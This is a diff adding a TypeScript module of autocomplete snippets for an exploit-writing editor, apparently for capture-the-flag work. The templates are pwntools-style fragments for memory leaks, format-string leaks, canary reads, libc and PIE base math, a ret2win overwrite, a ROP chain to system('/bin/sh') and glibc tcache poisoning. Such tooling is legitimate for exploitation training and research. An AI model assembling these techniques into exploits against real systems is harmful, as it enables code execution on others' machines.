@@ -1,0 +1,41 @@
+// Exploit-script templates: offered in the editor's autocomplete (type `leak`, `rop`, …) and in
+// the Snippets menu. ${name} fields: Tab jumps between them.
+
+export interface Snip { label: string; title: string; detail: string; template: string }
+
+export const SNIPPETS: Snip[] = [
+  { label: "leak_u64_line", title: "Leak: 8 raw bytes from a line", detail: "u64(recvline()[:8].ljust(8, b\"\\0\"))",
+    template: "${leak} = u64(recvline()[:8].ljust(8, b\"\\0\"))\nprint(hex(${leak}))" },
+  { label: "leak_libc_7f", title: "Leak: a libc/stack pointer (6 bytes ending in 0x7f)", detail: "u64(recvuntil(b\"\\x7f\")[-6:]…)",
+    template: "${leak} = u64(recvuntil(b\"\\x7f\")[-6:].ljust(8, b\"\\0\"))\nprint(hex(${leak}))" },
+  { label: "leak_until", title: "Leak: raw bytes before a delimiter", detail: "recvuntil(delim, drop=True)[-6:]",
+    template: "${leak} = u64(recvuntil(b\"${delim}\", drop=True)[-${6}:].ljust(8, b\"\\0\"))\nprint(hex(${leak}))" },
+  { label: "leak_hex", title: "Leak: printed as hex text (0x7f…)", detail: "int(recvline().strip(), 16)",
+    template: "recvuntil(b\"${prefix}\")\n${leak} = int(recvline().strip(), 16)\nprint(hex(${leak}))" },
+  { label: "leak_int", title: "Leak: printed as a decimal number (%ld)", detail: "int(recvline().strip())",
+    template: "recvuntil(b\"${prefix}\")\n${leak} = int(recvline().strip())\nprint(hex(${leak}))" },
+  { label: "leak_fmt", title: "Leak: format string %N$p", detail: "sendline(b\"%N$p\")",
+    template: "sendline(b\"%${7}$p\")\n${leak} = int(recvline().strip(), 16)\nprint(hex(${leak}))" },
+  { label: "canary", title: "Canary (its low byte is always 0)", detail: "u64(b\"\\0\" + recv(7))",
+    template: "recvuntil(b\"${marker}\")\ncanary = u64(b\"\\0\" + recv(7))\nprint(hex(canary))" },
+  { label: "libc_base", title: "libc base from a leak (+ system, /bin/sh)", detail: "libc_base = leak - off",
+    template: "libc_base = ${leak} - ${0x0}  # ${symbol} offset (Binary → Libc)\nsystem = libc_base + ${0x0}\nbinsh = libc_base + ${0x0}\nprint(hex(libc_base))" },
+  { label: "pie_base", title: "PIE base from a code leak", detail: "exe_base = leak - off",
+    template: "exe_base = ${leak} - ${0x0}  # offset of the leaked code address\nprint(hex(exe_base))" },
+  { label: "ret2win", title: "Overwrite rip with a function", detail: "b\"A\"*offset + p64(win)",
+    template: "payload = b\"A\" * ${offset} + p64(${win})\nsendline(payload)" },
+  { label: "rop_chain", title: "ROP chain: system(\"/bin/sh\")", detail: "flat(pad, pop_rdi, binsh, ret, system)",
+    template: "payload = flat(\n    b\"A\" * ${offset},\n    ${pop_rdi}, ${binsh},\n    ${ret},  # stack alignment for system()\n    ${system},\n)\nsendline(payload)" },
+  { label: "menu_fn", title: "Menu helper function", detail: "def add(idx, size, data): …",
+    template: "def ${add}(idx, size, data):\n    sendlineafter(b\"${> }\", b\"${1}\")\n    sendlineafter(b\"${index: }\", str(idx).encode())\n    sendlineafter(b\"${size: }\", str(size).encode())\n    sendafter(b\"${data: }\", data)\n" },
+  { label: "safe_linking", title: "Heap: safe-linking protect / reveal (glibc ≥ 2.32)", detail: "def protect(pos, ptr) / reveal(pos, val)",
+    template: "def protect(pos, ptr):  # what to write into a freed chunk at pos to make its next = ptr\n    return ptr ^ (pos >> 12)\n\ndef reveal(pos, val):  # the real next from a leaked value stored at pos\n    return val ^ (pos >> 12)\n" },
+  { label: "heap_base_tcache", title: "Heap: base from the last tcache entry's leak", detail: "heap_base = leak << 12",
+    template: "${leak} = u64(${recv(6)}.ljust(8, b\"\\0\"))\nheap_base = ${leak} << 12  # the last entry's next is NULL ^ (pos >> 12) = pos >> 12\nprint(hex(heap_base))" },
+  { label: "tcache_poison", title: "Heap: tcache poisoning (overwrite a freed chunk's next)", detail: "edit(idx, p64(protect(chunk, target)))",
+    template: "# chunk = the freed chunk's user ptr; target must be 16-byte aligned\n${edit}(${idx}, p64((${target}) ^ ((${chunk}) >> 12)))\n${add}(${0x28}, b\"x\")    # takes the poisoned chunk\n${add}(${0x28}, ${payload})  # returns target\n" },
+  { label: "cyclic_send", title: "Send a cyclic pattern", detail: "sendline(cyclic(n))",
+    template: "sendline(cyclic(${200}))" },
+  { label: "print_hex", title: "Print a value as hex", detail: "print(hex(x))",
+    template: "print(hex(${value}))" },
+];
